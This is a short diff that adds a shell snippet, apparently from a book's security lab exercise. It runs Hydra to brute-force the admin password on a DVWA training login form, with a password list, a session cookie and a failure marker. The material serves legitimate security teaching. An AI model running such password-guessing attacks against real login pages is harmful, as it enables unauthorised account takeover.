@@ -1,0 +1,6 @@
+cd ~/book06
+hydra -l admin -P pw.txt -t 2 -I dvwa.xoc.range \
+  https-get-form "/vulnerabilities/brute/:\
+username=^USER^&password=^PASS^&Login=Login:\
+H=Cookie\: PHPSESSID=$S; security=low:\
+H=User-Agent\: Mozilla/5.0 book06:F=incorrect"
